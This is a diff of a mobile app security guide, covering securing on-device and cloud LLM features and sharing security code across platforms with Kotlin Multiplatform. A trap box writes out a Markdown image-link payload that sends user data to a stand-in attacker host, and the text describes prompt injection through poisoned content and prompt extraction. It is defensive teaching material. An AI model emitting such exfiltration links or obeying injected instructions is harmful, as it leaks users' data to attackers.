+    inp["<small>UNTRUSTED INPUT</small><br/>Camera, share sheet, files,<br/>web pages, messages"]:::ext
+    subgraph before[" "]
+        app["<small>YOUR APP</small><br/>Redact, minimize, spotlight"]:::app
+        proxy["<small>YOUR BACKEND</small><br/>Proxy: auth, attestation,<br/>rate limit, holds the key"]:::srv
     end
-    subgraph backend["Your backend"]
-        proxy["Proxy: auth, attestation,<br/>rate limit, holds the key"]
+    model["<small>OUTSIDE: NEVER TRUSTED</small><br/>Model, on the device<br/>or at a provider"]:::ext
+    subgraph after[" "]
+        gate{{"<small>YOUR APP</small><br/>Gate: validate, ask the user,<br/>then run the tool"}}:::app
+        api["<small>YOUR BACKEND</small><br/>Authorizes the action again"]:::srv
     end
-    model[("Model: on-device<br/>or provider")]
     inp --> app
-    app -->|"prompt"| proxy
+    app --> proxy
     proxy --> model
+    app -.->|"on-device model:<br/>no proxy"| model
     model -->|"output: untrusted"| gate
-    gate --> tools
-    tools -->|"real action, re-authorized"| proxy
+    gate --> api
+    classDef ext fill:#FDECEC,stroke:#B83232,color:#1B1F23
+    classDef app fill:#EEF3FB,stroke:#2F5597,color:#1B1F23
+    classDef srv fill:#EAF6EE,stroke:#2E7D4F,color:#1B1F23
 ```
 
-*Figure 23: An AI feature's data flow: the model sits outside both trust boundaries*
+*Figure 31: An AI feature's data flow: the model sits outside both trust boundaries*
 
-The model sits outside both trust boundaries. Everything it returns passes through a gate you wrote in ordinary code, and every real action goes back through your server's authorization. For an on-device model the prompt skips the proxy, but the output gate doesn't change.
+The two large boxes hold what you control: the way in to the model, and the way out. The model sits outside both trust boundaries: your app's and your backend's. That holds even when it runs on the phone, because its output can still carry an attacker's instructions. Everything it returns passes through a gate you wrote in ordinary code, and every real action goes back through your server's authorization. For an on-device model the prompt skips the proxy, but the output gate doesn't change.
 
 The OWASP list is a good checklist for the rest of this chapter. The **OWASP Top 10 for LLM Applications 2026**, published on 3 August 2026, kept prompt injection and sensitive information disclosure at the top. Excessive agency rose to third and unbounded consumption to sixth, and System Prompt Leakage was broadened into "Hidden Context Exposure" ([OWASP GenAI Security Project](https://genai.owasp.org/resource/owasp-genai-llm-top-10-2026/)). Here is how the entries map to the sections below ([2026 final text](https://github.com/GenAI-Security-Project/GenAI-LLM-Top10/tree/main/2026/final)):
 
@@ -1222,7 +1350,7 @@ The OWASP list is a good checklist for the rest of this chapter. The **OWASP Top
 |---|---|
 | LLM01 Prompt Injection | §20.1 |
 | LLM02 Sensitive Information Disclosure | §20.2, §20.6 |
-| LLM03 Excessive Agency | §20.1 (confirmations, least privilege for tools) |
+| LLM03 Excessive Agency | §20.1 (confirmations, narrow tools, least privilege) |
 | LLM04 Supply Chain · LLM05 Data and Model Poisoning | §20.8 (shipped models); Chapter 15 |
 | LLM06 Unbounded Consumption | §20.4 |
 | LLM07 Misinformation | §20.5 |
@@ -1230,7 +1358,7 @@ The OWASP list is a good checklist for the rest of this chapter. The **OWASP Top
 | LLM09 Vector and Embedding Weaknesses | §20.2: embeddings of user data are user data |
 | LLM10 Improper Output Handling | §20.1, and the WebView rules in Chapter 16 |
 
-For agents that act on their own, OWASP maintains a separate **Top 10 for Agentic Applications**.
+For agents that act on their own, OWASP maintains a separate [**Top 10 for Agentic Applications**](https://genai.owasp.org/resource/owasp-top-10-for-agentic-applications-for-2026/). In the MASWE, prompt injection belongs to `MASWE-0050`, which now also maps to CWE-1427.
 
 > **Trap:** rendering model output as Markdown or HTML. If the output can include an image link, an injected instruction can make the model write `![](https://attacker.example/?d=<your user's data>)`. Your app then fetches the "image" and delivers the data. Render model output as plain text, or allowlist the hosts images may load from. This is LLM10 in practice.
 
@@ -1244,8 +1372,8 @@ Practically: classify what the feature needs, send the minimum, and redact befor
 
 Then consider whether an **on-device model** gets you enough:
 
-- **Android:** Gemini Nano runs in the **AICore** system service on supported devices. Apps reach it through the **ML Kit GenAI APIs**, which offer summarization, proofreading, rewriting, image description, speech recognition, and a general Prompt API ([Android Developers](https://developer.android.com/ai/gemini-nano)).
-- **Apple:** the **Foundation Models framework** (iOS 26+) gives apps the on-device model behind Apple Intelligence. At WWDC26 Apple added optional access to a larger **Private Cloud Compute** model through the same framework. It needs an entitlement rather than an API key, and usage limits apply ([Apple, WWDC26 session 241](https://developer.apple.com/videos/play/wwdc2026/241/)).
+- **Android:** Gemini Nano runs in the **AICore** system service on supported devices. Apps reach it through the **ML Kit GenAI APIs**, which offer summarization, proofreading, rewriting, image description, speech recognition, and custom prompts ([Android Developers](https://developer.android.com/ai/gemini-nano)). A preview agent API lets the model call your tools, for up to ten turns by default. Google says you are responsible for actions taken from the model's tool predictions ([ML Kit](https://developers.google.com/ml-kit/genai/agent/android)).
+- **Apple:** the **Foundation Models framework** (iOS 26+) gives apps the on-device model behind Apple Intelligence. At WWDC26 Apple added optional access to a larger **Private Cloud Compute** model through the same framework. It needs iOS 27 and an entitlement you apply for, rather than an API key, and usage limits apply ([Apple](https://developer.apple.com/documentation/foundationmodels/privatecloudcomputelanguagemodel); [WWDC26 session 241](https://developer.apple.com/videos/play/wwdc2026/241/)). A prompt sent there leaves the device, so classify it like any other transfer.
 
 On-device inference keeps the prompt on the phone, but it doesn't solve prompt injection. An on-device model reads the same poisoned calendar entry. It changes where your data goes and what inference costs, not how you must handle the output. Availability varies by device, so you still need a fallback (§20.5).
 
@@ -1255,7 +1383,7 @@ One more on-device data flow to know about. Android 17 deprecates `ContentCaptur
 
 If it's in the app, it's public. This is Chapter 15's problem with a new cost dimension: leaked model keys are billed to you by the token, and the bill arrives faster than your monitoring.
 
-Proxy through your backend, always (Chapter 12's Backend-for-Frontend). No configuration of client-side key storage makes an in-app model provider key safe, for the reasons in Chapter 1. If you'd rather not run the proxy yourself, a managed one works as long as it keeps the key server-side and checks the caller. **Firebase AI Logic**, for example, holds the Gemini key on Google's side and can require **Firebase App Check**, which is backed by Play Integrity and App Attest ([Firebase](https://firebase.google.com/docs/ai-logic/app-check)).
+Proxy through your backend, always (Chapter 12's Backend-for-Frontend). No configuration of client-side key storage makes an in-app model provider key safe, for the reasons in Chapter 1. If you'd rather not run the proxy yourself, a managed one works as long as it keeps the key server-side and checks the caller. **Firebase AI Logic**, for example, holds the Gemini key on Google's side and checks callers with **Firebase App Check**, which is backed by Play Integrity and App Attest. Firebase began enforcing that check automatically in all projects on 2 November 2026 ([Firebase](https://firebase.google.com/docs/ai-logic/app-check)).
 
 The same logic applies to the **system prompt**: it isn't a secret either. Anything you put in the model's context can be coaxed back out, and that is LLM08. Never put credentials, internal URLs, or authorization rules in a prompt and rely on the model to keep them.
 
@@ -1265,13 +1393,13 @@ An unattested endpoint behind a metered model is a billing incident waiting to h
 
 This is the clearest business case for attestation you'll ever get to write, and it's worth using: **an attacker doesn't need to steal any data to hurt you here. They only need to spend your inference budget.** That framing lands with finance stakeholders in a way that "defense in depth" doesn't.
 
-Rate limit per account and per device. Require App Attest assertions or Play Integrity tokens on the inference path (Chapters 9 and 10). Cap tokens per request and per day, and alert on volume anomalies rather than discovering them on the invoice.
+Rate limit per account and per device. Require App Attest assertions or Play Integrity tokens on the inference path (Chapters 9 and 10). Cap tokens per request and per day, and alert on volume anomalies rather than discovering them on the invoice. Make the cap stop the calls, not only send an alert: a loop can spend the budget before anyone reads the message (LLM06).
 
 ### 20.5 What happens when the model is wrong?
 
 Not *if*. Define the fallback path, the timeout, and the user-visible behavior for when the model fails, times out, returns something unusable, or isn't available on this device at all. A feature with no fallback is an outage with a friendlier name.
 
-For anything consequential, keep a human in the loop, and make the model's role legible to the user so they can apply their own judgment. OWASP's LLM07, Misinformation, rose in 2026 because its incident data showed wrong answers driving real decisions more often than practitioners' votes assumed. The 2026 edition also makes a point worth building in: separate generation from execution, and decide whether a proposed action is allowed in your own logic, not by asking a model ([OWASP LLM Top 10 2026 text](https://github.com/GenAI-Security-Project/GenAI-LLM-Top10/tree/main/2026/final), LLM03 and LLM07).
+For anything consequential, keep a human in the loop, and make the model's role legible to the user so they can apply their own judgment. OWASP's LLM07, Misinformation, rose in 2026 because its incident data showed wrong answers driving real decisions more often than practitioners' votes assumed. The 2026 edition also makes a point worth building in: separate generation from execution. Your own logic decides whether a proposed action is allowed. Don't ask a model to decide ([OWASP LLM Top 10 2026 text](https://github.com/GenAI-Security-Project/GenAI-LLM-Top10/tree/main/2026/final), LLM03 and LLM07).
 
 ### 20.6 What are you logging?
 
@@ -1279,7 +1407,7 @@ Prompts and completions frequently contain user data. If your observability pipe
 
 ### 20.7 The eval question, which is a security question
 
-One more, less obvious. Without an **eval set**, a fixed collection of test prompts with expected behavior, you can't tell whether a change to your prompt, your retrieval, or your model version broke a safety property you were relying on. Evaluation is usually framed as a quality practice. It is also how you detect regressions in behavior you're treating as a control. Put known injection attempts in the set, and fail the build when one succeeds. At WWDC26 Apple added an evaluations framework alongside Foundation Models for exactly this kind of check ([Apple, WWDC26 session 241](https://developer.apple.com/videos/play/wwdc2026/241/)).
+One more, less obvious. An **eval set** is a fixed collection of test prompts with expected behavior. Without one, you can't tell whether a change to your prompt, your retrieval, or your model version broke a safety property you were relying on. Evaluation is usually framed as a quality practice. It is also how you detect regressions in behavior you're treating as a control. Put known injection attempts in the set, and fail the build when one succeeds. At WWDC26 Apple added an evaluations framework alongside Foundation Models for exactly this kind of check ([Apple, WWDC26 session 241](https://developer.apple.com/videos/play/wwdc2026/241/)).
 
 ### 20.8 Models you ship are code you ship
 
@@ -1303,7 +1431,7 @@ If you bundle model weights or a fine-tuned adapter in the app, treat them like 
 
 ## Chapter 21: Kotlin Multiplatform — what can be shared
 
-**Kotlin Multiplatform (KMP)** lets you write shared Kotlin code once and compile it for Android, iOS, and other targets, while keeping native UI or sharing that too with Compose Multiplatform. It's no longer niche. JetBrains' Developer Ecosystem surveys found its usage more than doubled in a year, from 7% of respondents in 2024 to 18% in 2025 ([Kotlin docs](https://kotlinlang.org/docs/multiplatform/multiplatform-reasons-to-try.html)). Its Android and iOS targets have been Stable since late 2023. Published security guidance for it is scarce, so this chapter works from the platform mechanisms up *(reasoned)*.
+**Kotlin Multiplatform (KMP)** lets you write shared Kotlin code once and compile it for Android, iOS, and other targets, while keeping native UI or sharing that too with Compose Multiplatform. It's no longer niche. JetBrains' Developer Ecosystem surveys found its usage more than doubled in a year, from 7% of respondents in 2024 to 18% in 2025 ([Kotlin docs](https://kotlinlang.org/docs/multiplatform/multiplatform-reasons-to-try.html)). Its Android and iOS targets have been Stable since late 2023. Published security guidance for it is scarce, so this chapter works from the platform mechanisms up *(reasoned)*. By the end you'll be able to look at any piece of security code and say whether it belongs in shared code or on each platform.
 
 The mechanism you'll use most is **`expect`/`actual`**: shared code declares an `expect` function or type, and each platform's source set supplies the `actual` implementation. Expected and actual *functions and properties* are stable. Expected and actual *classes* are still Beta and print a compiler warning. That's one more reason to prefer an interface in common code with platform implementations injected, which is also easier to test.
 
@@ -1311,7 +1439,7 @@ The mechanism you'll use most is **`expect`/`actual`**: shared code declares an 
 
 The rule is: **share the logic and the contracts; keep the platform trust primitives native.**
 
-The reasoning is what matters, because it lets you classify anything not on the list. **Anything whose security derives from platform hardware or a vendor's attestation service can't be abstracted without losing the property that made it valuable.** A Keystore key is protected because a specific trusted application in a specific TEE enforces its authorizations. There's no cross-platform abstraction of that. Android and iOS have two different mechanisms with a similar shape.
+The reasoning is what matters, because it lets you classify anything not on the list. **If its security comes from platform hardware, or from a vendor's attestation service, keep it native.** Abstract it and you lose the property that made it valuable. A Keystore key is protected because a specific trusted application in a specific TEE enforces its authorizations. There's no cross-platform abstraction of that. Android and iOS have two different mechanisms with a similar shape.
 
 What you *can* share is everything around it, and that turns out to be most of the code.
 
@@ -1323,7 +1451,7 @@ What you *can* share is everything around it, and that turns out to be most of t
 
 | Option | What it is | Trade-off |
 |---|---|---|
-| Interface in common code, platform `actual`s | Tink or the JCA on Android; Apple's CryptoKit or Security framework on iOS | Most control, most review surface. Kotlin/Native calls Objective-C and C APIs directly but can't import Swift-only APIs. CryptoKit is Swift-only, so you need a small Swift wrapper exposed to Objective-C, or you use the Security framework instead. (Swift export, currently Alpha, works in the other direction: it exposes Kotlin to Swift without Objective-C headers.) |
+| Interface in common code, platform `actual`s | Tink or the JCA on Android; Apple's CryptoKit or Security framework on iOS | Most control, most review surface. Kotlin/Native calls Objective-C and C APIs directly but can't import Swift-only APIs. CryptoKit is Swift-only, so you need a small Swift wrapper exposed to Objective-C, or you use the Security framework instead. ([Swift export](https://kotlinlang.org/docs/native-swift-export.html), Beta since Kotlin 2.5.0, works in the other direction: it exposes Kotlin to Swift without Objective-C headers.) |
 | `cryptography-kotlin` (`dev.whyoleg.cryptography`) | A KMP library that wraps platform providers (JCA, OpenSSL, CryptoKit, WebCrypto) behind one API | Less code, but it's a community project at 0.x (0.6.0 at the time of writing), so pin the version and review it like any dependency |
 | Server-side | Don't do the crypto on the device at all | Often the right answer for anything a backend could own |
 
@@ -1336,6 +1464,8 @@ Define your `expect` declarations, or your shared interfaces, around **intent**,
 `expect fun getKeystoreKey(alias: String): Key` leaks Android's model into shared code, and it won't map cleanly onto the Secure Enclave. As Chapter 4 explains, the Secure Enclave holds only asymmetric keys: P-256 elliptic-curve keys, plus ML-KEM and ML-DSA post-quantum keys from iOS 26. It has no symmetric keys and doesn't encrypt your data directly.
 
 `expect suspend fun storeToken(token: String, requiringUserAuth: Boolean)` describes what you want and implements cleanly on both platforms, because it leaves each `actual` free to use the right primitive.
+
+A shared settings library is an easy way to get this wrong. `multiplatform-settings`, for example, wraps `SharedPreferences` on Android and `NSUserDefaults` on iOS, and neither is protected storage. It also has a `KeychainSettings` class for Apple platforms ([project README](https://github.com/russhwolf/multiplatform-settings)). Keep tokens behind your own interface, as in the example below.
 
 This sounds like an API design point. It's also a security point: an abstraction that forces one platform's mechanism onto the other produces implementations that quietly weaken to fit the interface.
 
@@ -1355,7 +1485,7 @@ interface SecureTokenStore {
 
 ### 21.3 Two practical cautions
 
-**Your platform implementations need equivalent review.** Shared code gets read by everyone. Platform-specific code often gets read by one person. The iOS implementation that stores a token with `kSecAttrAccessibleAlways` because it fixed a background bug is exactly the kind of thing that survives in a KMP codebase, because the Android reviewers never opened that file. (`kSecAttrAccessibleAlways` has been deprecated since iOS 12. §4.4 explains the class to use.) Make `iosMain` and `androidMain` changes require a reviewer from that platform.
+**Your platform implementations need equivalent review.** Shared code gets read by everyone. Platform-specific code often gets read by one person. Suppose the iOS code stores a token with `kSecAttrAccessibleAlways`, because that fixed a background bug. That mistake survives in a KMP codebase, because the Android reviewers never opened the file. (`kSecAttrAccessibleAlways` has been deprecated since iOS 12. §4.4 explains the class to use.) Make `iosMain` and `androidMain` changes require a reviewer from that platform.
 
 **Budget for CI cost.** Multiplatform builds need macOS runners for the iOS targets. That's a real line item rather than an afterthought, and per Chapter 15 it's another runner to harden and monitor.
 
